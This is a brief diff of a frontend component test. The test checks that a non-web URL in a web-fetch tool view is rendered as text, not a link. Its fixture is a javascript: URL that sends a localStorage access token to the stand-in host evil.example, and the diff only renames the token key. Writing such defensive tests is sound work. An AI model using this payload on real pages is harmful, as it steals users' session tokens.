@@ -122,7 +122,7 @@ describe('tool detail components', () => {
   })
 
   it('shows a non-web webfetch url as text, never as a link', () => {
-    const url = "javascript:fetch('https://evil.example/?t='+localStorage.kern_access_token)"
+    const url = "javascript:fetch('https://evil.example/?t='+localStorage.getItem('opencuria:access-token'))"
     const wrapper = mount(ToolDetailWebfetch, {
       props: {
         part: makePart({
